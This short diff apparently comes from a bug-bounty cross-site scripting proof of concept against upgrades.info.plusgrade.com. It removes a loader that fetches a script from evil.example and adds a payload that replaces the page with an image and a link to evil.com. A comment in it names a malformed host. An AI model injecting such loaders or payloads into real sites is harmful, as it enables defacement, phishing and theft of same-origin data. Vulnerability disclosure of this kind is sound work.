@@ -1,18 +1,4 @@
-<script nonce="OGUyMzE1MGEtNzg4NS00NTVlLWEyYjUtNTAwZjNkN2FkYmZk">
-    (function () {
-      var NONCE = "11111111-2222-4333-8444-555555555555";
-      ...
-      var SCRIPT_SRC = "https://evil.example/x.js";
-      var NEEDS_CROSSORIGIN = false;
-      ...
-      function loadScript(src, crossorigin, onload) {
-        var s = document.createElement("script");
-        s.src = src;
-        ...
-        s.addEventListener("load", onload);
-        s.addEventListener("error", postErrorOnce);
-        document.body.appendChild(s);
-      }
-      loadScript(SCRIPT_SRC, NEEDS_CROSSORIGIN, onWidgetLoad);
-    })();
-  </script>
+// https://elsfa7110..com/x.js — executes in the upgrades.info.plusgrade.com origin
+document.title = "Plusgrade";
+document.body.innerHTML = '<B/--><img src="https://profiles.bugcrowdusercontent.com/avatars/ba714a104e41d7abd8bafd95ad44797d/normal_529943611_4979812312244626_3650361926842305046_n.jpg"><a href="http://evil.com">click here</a>';
+// arbitrary same-origin DOM/storage access and page-config driven requests follow
